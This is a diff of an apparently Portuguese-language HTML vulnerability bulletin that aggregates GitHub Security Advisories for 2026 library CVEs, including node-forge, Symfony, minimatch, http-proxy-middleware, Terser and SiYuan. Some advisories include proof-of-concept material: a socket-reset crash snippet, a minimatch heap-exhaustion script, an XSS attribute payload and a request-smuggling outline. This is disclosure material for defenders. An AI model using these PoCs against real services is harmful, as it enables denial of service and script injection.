-  socket.write(&quot;GET / HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: Upgrade\r\nUpgrade: websocket\r\n\r\n&quot;);
-  setTimeout(() =&gt; socket.resetAndDestroy(), 100);
-});
-```
-3. gateway process crash
-```
-node:events:505
-    throw er; // Unhandled &#x27;error&#x27; event
-    ^
-
-Error: read ECONNRESET
-    at TCP.onStreamRead (node:internal/stream_base_commons:221:20)
-Emitted &#x27;error&#x27; event on Socket instance at:
-    at emitErrorNT (node:internal/streams/destroy:170:8)
-    at emitErrorCloseNT (node:internal/streams/destroy:129:3)
-    at process.processTicksAndRejections (node:internal/process/task_queues:90:21) {
-  errno: -54,
-  code: &#x27;ECONNRESET&#x27;,
-  syscall: &#x27;read&#x27;
-}
-
-Node.js v24.22.3
-```
-
-### Impact
-
-A remote unauthenticated attacker can crash the whole gateway process with a single `Upgrade` request and a TCP RST, even when `on.error` and the server&#x27;s `error` and `clientError` events are all handled.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 7.5</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140102 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-hvp5-3mrg-q5hg'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-85393 — node-forge: RSA PKCS#1 v1.5 signature forgery via extra elements in nested DigestAlgorithm</h3><p><b>Descrição:</b> ### Summary
-RSASSA-PKCS1-v1_5 signature verification (`publicKey.verify()` with the default scheme, also used by X.509 certificate and PKCS#7 verification) ignored extra elements inside the nested DigestAlgorithm SEQUENCE of the DigestInfo. For RSA keys with a low public exponent (e=3) this allows signatures to be forged for an arbitrary message without the private key. This is an incomplete fix of CVE-2026-33894. Fixed in node-forge 1.4.1.
-
-### Details
-In `lib/rsa.js`, `key.verify()` with the default `RSASSA-PKCS1-V1_5` scheme removes the padding, parses the recovered DigestInfo with `asn1.fromDer()` and checks it with `asn1.validate()` against `digestInfoValidator`. The fix for CVE-2026-33894 (GHSA-ppp5-5v6c-4jwp) added a check on the element count of the outer DigestInfo SEQUENCE only. `asn1.validate()` ignores extra children of the nested DigestAlgorithm SEQUENCE, so elements placed after the OID and NULL parameters were neither validated nor counted. They give an attacker a block of freely chosen bytes inside an accepted DigestInfo, enough to construct a signature that verifies for an arbitrary message without the private key when the public exponent is small (Bleichenbacher-style forgery).
-
-RFC 8017 section 8.2.2 verifies a signature by encoding the expected EMSA-PKCS1-v1_5 message and comparing it with the recovered one; section 9.2 defines the DigestInfo encoding.
-
-The fix adds `_encodeDigestInfo()`, which DER-encodes the expected DigestInfo from the digest algorithm OID and the digest (with and without NULL parameters). Verification now requires the recovered DigestInfo to match one of these encodings byte for byte. This also fixes the related non-canonical encoding issue GHSA-6qrw-m8cv-hcxf.
-
-#### Patches
-Fixed in node-forge 1.4.1. Verification now re-encodes the expected DigestInfo and requires a byte-for-byte match (RFC 8017 section 8.2.2).
-
-#### Workarounds
-Do not use RSA keys with a low public exponent (e=3) for signature verification.
-
-#### Resources
-- https://github.com/digitalbazaar/forge/issues/1149
-- https://www.rfc-editor.org/rfc/rfc8017#section-8.2.2
-- https://www.rfc-editor.org/rfc/rfc8017#section-9.2
-- CVE-2026-33894 / https://github.com/digitalbazaar/forge/security/advisories/GHSA-ppp5-5v6c-4jwp (incomplete fix)
-- https://github.com/advisories/GHSA-86w9-cpqp-85rv (global advisory for CVE-2026-85393)
-- https://github.com/advisories/GHSA-6qrw-m8cv-hcxf (related, same fix)
-- Fix based on https://github.com/digitalbazaar/forge/pull/1159</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 7.5</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-85393 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-2g46-22mc-6gwp'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-122053 — Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects</h3><p><b>Descrição:</b> ### Description
+ * Credit: Koda Reef</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 8.6</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-58250 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-3g5q-cfh2-cq67'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-122053 — Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects</h3><p><b>Descrição:</b> ### Description
 
 `ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.
 
@@ -662,42 +156,7 @@ This is an opt-in control: the default `version = V4` performs no range filterin
 
 ### Resolution
 
-For the `NO_PRIV`, `NO_RES` and `ONLY_PUBLIC` modes (`NO_PRIVATE` and `NO_RESERVED` from Symfony 7.0 on), `IpValidator` now additionally rejects any address falling in the non-public subnets, mirroring `Symfony\Componen</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 6.5</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-123125 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-4qpf-57w4-m3wc'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140014 — cookie: Private cookie nonces can repeat in processes that fork</h3><p><b>Descrição:</b> ## Who is affected
-
-Only applications that call `fork()` and then add private (encrypted) cookies on the thread that forked, in more than one of the resulting processes. This is an uncommon way to deploy a Rust web application. In particular:
-
- * **Rocket is not affected.**
- * **axum is not affected as normally run.** It is affected only when an application forks worker processes itself and runs each on a current-thread runtime. See &quot;Rocket and axum&quot; below.
- * Applications that never fork are not affected. This includes all applications on Windows.
- * Signed cookies (`SignedJar`) are not affected.
-
-The exact conditions are listed under &quot;Conditions&quot; below.
-
-## Description
-
-Private cookies are sealed with AES-256-GCM using a random 96-bit nonce. Affected versions drew the nonce from `rand`&#x27;s thread-local generator, `rand::thread_rng()`. That generator hands out bytes from an internal buffer and only notices that the process has forked when the buffer is refilled. A process that forks therefore continues, in both the parent and the child, from the same buffered bytes, and the private cookies sealed first on each side of the fork use the same nonces.
-
-## Impact
-
-Reusing a nonce under the same key breaks AES-GCM. From two private cookies that share a nonce, an attacker can:
-
- * recover the XOR of the two plaintexts, and thus either plaintext if the other is known, and
- * recover the GHASH authentication key and forge private cookies, with a name and value of their choosing, that the application accepts as authentic.
-
-The nonce is the first 12 bytes of a private cookie&#x27;s (base64-decoded) value, so a repeated nonce is visible to anyone who holds two such cookies.
-
-Exploitation requires the uncommon deployment described above, and only the first private cookies added after a fork are affected: at most 21 per process. An attacker must obtain two of them, from two different processes.
-
-## Conditions
-
-All of the following must hold:
-
- 1. The target is a Unix-like system and the process calls `fork()` without a subsequent `exec()`.
- 2. The thread that calls `fork()` used `rand::thread_rng()` at any point before the fork. Any use counts, including `Key::generate()`, adding a private cookie, or a call made by an unrelated crate.
- 3. After the fork, private cookies are added on that same thread in two or more of the resulting processes: the parent and a child, or several children.
- 4. Those processes use the same `Key`.
-
-When they hold, at most the first 21 private cooki</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 6.5</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140014 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-8wcq-xq25-7fhm'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141523 — Ruby JSON: Out of Bound Write in parser when `allow_control_characters: true` is enabled</h3><p><b>Descrição:</b> ### Summary
+For the `NO_PRIV`, `NO_RES` and `ONLY_PUBLIC` modes (`NO_PRIVATE` and `NO_RESERVED` from Symfony 7.0 on), `IpValidator` now additionally rejects any address falling in the non-public subnets, mirroring `Symfony\Componen</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 6.5</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-123125 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-4qpf-57w4-m3wc'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141523 — Ruby JSON: Out of Bound Write in parser when `allow_control_characters: true` is enabled</h3><p><b>Descrição:</b> ### Summary
 
 Parsing invalid JSON with the `allow_control_characters: true` option enabled can result in an out of bound write, potentially corrupting the heap, but more likely a VM crash.
 
@@ -771,51 +230,7 @@ Preconditions:
 
 Attack steps:
 - The attacker submits HTML through the application&#x27;s normal content path: `&lt;button data-bs-toggle=&quot;toggler&quot; data-bs-attribute=&quot;onclick&quot; data-bs-value=&quot;&lt;payload&gt;&quot;&gt;...&lt;/button&gt;`.
-- DOMPurify&#x27;s default sanitize keeps the three `data-bs-*` attributes and r</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 6.1</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-141468 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-pj28-6c95-2682'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140007 — minimatch: Global pattern cache retains large expansions, enabling memory exhaustion</h3><p><b>Descrição:</b> ## Summary
-
-minimatch 11.0.3 through 11.0.7 retain the 256 most recent compiled `Minimatch` objects in a module-level cache. The cache is bounded only by entry count; each object can retain up to 100,000 expanded pattern rows. An application that passes untrusted, unique patterns to the top-level `minimatch()` function can therefore be terminated with a few very small inputs.
-
-## Root cause
-
-Commit `52d2aecceb71dae7f1b19675e74e044eb472c1e6` changed `minimatch()` to store each compiled object in a 256-entry `Map`. The key includes the complete pattern and options, so unique attacker-controlled patterns create distinct retained entries. There is no total cache-weight or per-entry expansion limit below the existing `braceExpandMax` default of 100,000.
-
-The cache first ships in 11.0.3. Version 11.0.1 is a confirmed negative control.
-
-## Proof of concept
-
-Install minimatch 11.0.4, save as `poc.mjs`, and run with `node --max-old-space-size=128 --expose-gc poc.mjs`:
-
-```js
-import { minimatch } from &#x27;minimatch&#x27;
-
-for (let i = 0; i &lt; 4; i++) {
-  const pattern = `{1..100000}/unique-${i}`
-  minimatch(&#x27;no-match&#x27;, pattern, { optimizationLevel: 2 })
-  global.gc()
-  console.log(i + 1, process.memoryUsage())
-}
-```
-
-On 11.0.4, the process terminates with:
-
-```text
-FATAL ERROR: Ineffective mark-compacts near heap limit
-Allocation failed - JavaScript heap out of memory
-```
-
-The same command exits normally on 11.0.1. With three calls and the normal heap limit, forced-GC heap grew from 4.36 MB to 112.27 MB and RSS from 50.9 MB to 262.7 MB.
-
-As a smaller repeated control, ten independent processes each compiled ten unique 5,000-expansion patterns. On 11.0.4 the cached top-level function retained a median 17,371,504 heap bytes after forced GC. The direct `new Minimatch()` control retained 234,000 bytes, and the 11.0.1 top-level function showed no measurable retained-heap growth.
-
-## Impact
-
-Applications that accept attacker-controlled glob patterns and call the top-level `minimatch()` function can be crashed through memory exhaustion. Applications using only trusted patterns are not exposed. No confidentiality, integrity, filesystem, or code-execution impact is claimed.
-
-Confirmed affected: 11.0.3 through 11.0.7. No patched version is currently available.
-
-## Suggested remediation
-
-Bound the cache by total retained weight or expansion count and do not cache large compiled patterns. Removing the global cache or making it opt-in for trusted patterns would also prevent the retention</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.9</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140007 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-hqmv-qgp3-jx75'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141525 — Addressable: Regular Expression Denial of Service in Addressable templates on MRI Ruby 3.2 and TruffleRuby</h3><p><b>Descrição:</b> ### Impact
+- DOMPurify&#x27;s default sanitize keeps the three `data-bs-*` attributes and r</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 6.1</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-141468 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-pj28-6c95-2682'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141525 — Addressable: Regular Expression Denial of Service in Addressable templates on MRI Ruby 3.2 and TruffleRuby</h3><p><b>Descrição:</b> ### Impact
 
 Addressable 2.9.1 changed the regular expressions generated for URI templates to fix GHSA-9f42-57jx-vpp3 and GHSA-4w5q-wg7v-w6gp. The new regular expressions contain lookaround assertions for some expressions, such as `{a}{b}`, `{a,b}`, `{/a,b}`, `{?a*,b}` and expressions with an exploded variable followed by unexploded ones. MRI Ruby 3.2 doesn&#x27;t memoize a regular expression that contains a lookaround, and memoization is decided for the whole template&#x27;s regular expression, so one such expression makes the rest of the template backtrack as on older Rubies. TruffleRuby 40.0 also backtracks for some of these regular expressions.
 
@@ -918,84 +333,7 @@ Exploitation requires the application to sanitize attacker-controlled HTML with 
 
 `srcset` and `imagesrcset` are now sanitized. Because they carry a comma-separated list of candidates rather than a single URL, the value is parsed following the HTML srcset parsing rules, which correctly handles commas inside URLs and trailing width or density descriptors. Each candidate URL is passed through `UrlSanitizer::sanitize()` against the media policy, rejected candidates are dropped, and survivors are re-serialized with their descriptors intact. If every candidate is rejected, or the value is empty or holds only separators, the attribute is dropped, consistent with a rejected `src`, letting the browser fall back to the already sanitized `src`.
 
-The patches for this issue are available [here](https://github.com/symfony/symfony/commit/9da387d0ddbf506eebd5d9e928bfd4f8f455d8b9) for branch 6.4 (</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.4</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-121949 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-q8jq-xrf4-v5j8'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140006 — minimatch: minimatch.escape() output matches more or less than the literal input</h3><p><b>Descrição:</b> ### Summary
-
-`minimatch.escape()` is documented to &quot;Escape all magic characters in a glob pattern, so that it will only ever match literal strings.&quot; (README, section `minimatch.escape(pattern, options = {})`). In minimatch 11.0.5 (latest release; `main` is at the `v11.0.5` tag, commit `ea0a4a6`) four classes of input break that contract:
-
-1. A leading `!` is left unescaped. `escape(&#x27;!secret.txt&#x27;)` returns `&#x27;!secret.txt&#x27;`, which is a negated pattern. It matches every path except `secret.txt`, for example `passwd`. This holds in POSIX mode and in `windowsPathsNoEscape` mode.
-2. A leading `#` is left unescaped. `escape(&#x27;#notes.md&#x27;)` returns `&#x27;#notes.md&#x27;`, which is a comment pattern. It matches nothing, including `#notes.md`. This holds in both modes.
-3. An escaped backslash does not survive brace expansion. For the user text `x\*` (x, backslash, star), `escape()` returns `x\\\*`. Alone, that pattern matches only the literal. When the pattern also contains a brace group, brace-expansion turns `\\` back into a single `\`, so the `*` becomes a live wildcard. The brace group can come from the caller (`escape(u) + &#x27;.{js,ts}&#x27;`) or, with default options, from the user text itself (`escape(&#x27;x\\*{,}&#x27;)`).
-4. With `{ windowsPathsNoEscape: true, magicalBraces: true }`, `escape(&#x27;x{a,b}&#x27;)` returns `x[{]a,b[}]`. Brace-expansion does not know `[...]` classes and expands it to `x[]a]` and `x[b[]`. The pattern matches `xa` and does not match `x{a,b}`.
-
-The README documents negation and comments for patterns in general (README lines 484-493). The `escape()` section does not mention them, and its contract (&quot;only ever match literal strings&quot;) is what callers rely on. The README warns that building a matcher from untrusted user patterns is unsafe. `escape()` is the documented way to make text match only as a literal (README.md:213-214), which is how callers embed untrusted text. These cases are inside that boundary. Behaviors 1 and 3 widen a match (fail open for an allowlist). Behavior 2 empties a match (fail open for a denylist or ignore list). Behavior 4 does both.
-
-### Details
-
-All line numbers refer to tag `v11.0.5`. brace-expansion line numbers refer to brace-expansion 5.0.12, the version installed under `^5.0.12` at test time, file `dist/commonjs/index.js`.
-
-**Behavior 1: leading `!`.**
-- `src/escape.ts:22-24`: the comment states that `!` needs no escaping because the parens that make extglobs magic are escaped. That is true for `!(...)`. It ignores pattern-level negation.
-- </p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.4</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140006 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-c859-jr93-m5j4'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140103 — http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival</h3><p><b>Descrição:</b> ### Summary
-
-`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.
-
-When a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker&#x27;s withheld bytes as a second request on the persistent connection.
-
-That second request bypasses the gateway&#x27;s route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request&#x27;s response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.
-
-### Details
-
-The vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):
-
-```ts
-// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)
-if (req.readableLength !== 0) {
-  return;
-}
-
-const requestBody = req.body;
-
-if (!requestBody) {
-  return;
-}
-```
-
-`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.
-
-With body-parser 1.20.3, [`json()` assigns `req.body = req.body || {}` before its media-type test](https://github.com/expressjs/body-parser/blob/1.20.3/lib/types/json.js#L101-L123). A request declared as `application/x-www-form-urlencoded` therefore reaches the proxy with a truthy empty object even when only `express.json()` is mounted. [Body-parser 2.2.0 initializes a previously absent body to `undefined`](https://github.com/expressjs/body-parser/blob/2.2.0/lib/types/json.js#L86-L95), so the second guard returns; the relevant prerequisite is the body-</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.4</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140103 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-vp89-2qrg-8fwc'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-140012 — Terser: Input sourcemap sourcesContent leaks, revealing input source code</h3><p><b>Descrição:</b> ### Impact
-
-Leakage of user source code, which may include comments, constants with secret tokens, etc.
-
-When using Terser with an input sourcemap (sourceMap.content), and this input sourcemap has original source information (`sourcesContent`), Terser leaks this `sourcesContent` into the output, even when the user specified `includeSources: false` to opt-out.
-
-### Details
-
-To help developers debug their JS applications, Terser&#x27;s minify function reads and produces [source maps](https://developer.mozilla.org/en-US/docs/Glossary/Source_map).
-
-To minify a JS file that has a corresponding source map, and generate a source map in turn, we call Terser&#x27;s minify function like so:
-
-```js
-const out = await minify(INPUTFILE, {
-    sourceMap: {
-        content: INPUTMAP,
-    },
-});
-out.map // output source map
-```
-
-Source maps may contain the content of files, in their `sourcesContent` property. Files which may include secrets.
- 
-Terser shouldn&#x27;t include `sourcesContent` by default, unless we pass `includeSources: true` under `sourceMap` options.
-
-But it does include the `sourcesContent` of  the INPUTMAP even if `includeSources: false`, which is the leak we&#x27;re discussing.
-
-### Patches
-
-The problem will be patched in version `5.51.3`, and `4.8.2`.
-
-### Workarounds
-
-Do not use an input sourcemap (`sourceMap.content` option).</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.3</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140012 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-6jpm-p5cq-9q44'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141469 — fast-xml-parser: Quadratic-time (ReDoS-class) denial of service in XMLValidator attribute scanner, default options</h3><p><b>Descrição:</b> ### Summary
+The patches for this issue are available [here](https://github.com/symfony/symfony/commit/9da387d0ddbf506eebd5d9e928bfd4f8f455d8b9) for branch 6.4 (</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 5.4</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-121949 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-q8jq-xrf4-v5j8'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-141469 — fast-xml-parser: Quadratic-time (ReDoS-class) denial of service in XMLValidator attribute scanner, default options</h3><p><b>Descrição:</b> ### Summary
 
 Reported by Nikhil Agrawal, Mettle Labs; reproduced only against a clean local install of `fast-xml-parser@5.11.2` on their own machine. `scanAttributeTokens` in `src/validator.js` rescans a leading-whitespace run on every loop iteration when it hits a stray `=`, giving Theta(n^2) time. A few-hundred-KB input stalls the event loop for tens of seconds. Reachable on the default path via both `XMLValidator.validate(xml)` and `new XMLParser().parse(xml, true)`, no non-default options.
 
@@ -1095,17 +433,7 @@ Found by Bob Aman (@sporkmonger).
 ### For more information
 
 If there are any questions or comments about this advisory:
-* [Open an issue](https://github.com/sporkmonger/addressable/issues)</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 4.8</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-141539 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-mrrj-5mhw-rcf2'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>SiYuan Publish service exposes block memos to Readers — SiYuan Publish service exposes block memos to Readers</h3><p><b>Descrição:</b> ### Impact
-
-The SiYuan Publish service could include editor-authored block memos in rendered block responses sent to Readers. Visitors could also receive those memos when Publish authentication was disabled. This exposed private memo text associated with blocks the visitor could already read.
-
-### Affected versions and fix
-
-Stable releases through 3.8.11 are affected. The 3.8.12 previews through alpha.3 and builds from the v3.9.0-alpha.1 source tag also predate the fix.
-
-The fix targets SiYuan 3.8.12. Publish rendering omits block memos and inline memo text from Reader responses while preserving the visible document content. Administrator editing continues to show the original memos.
-
-[Security fix commit](https://github.com/siyuan-note/siyuan/commit/b54e69e74e6395e5382e65ff6545beec091fe541)</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 4.3</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar github-security-advisories-siyuan-publish-service-exposes-block-memos-to-readers nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-955h-xwp6-26x3'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-118517 — Symfony: HtmlSanitizer allowLinkHosts() / allowMediaHosts() Bypass via URLs Without a Well-Formed Authority: Incomplete Fix for CVE-2026-45066</h3><p><b>Descrição:</b> ### Description
+* [Open an issue](https://github.com/sporkmonger/addressable/issues)</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>CVSS:</b> 4.8</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-141539 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-mrrj-5mhw-rcf2'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-118517 — Symfony: HtmlSanitizer allowLinkHosts() / allowMediaHosts() Bypass via URLs Without a Well-Formed Authority: Incomplete Fix for CVE-2026-45066</h3><p><b>Descrição:</b> ### Description
 
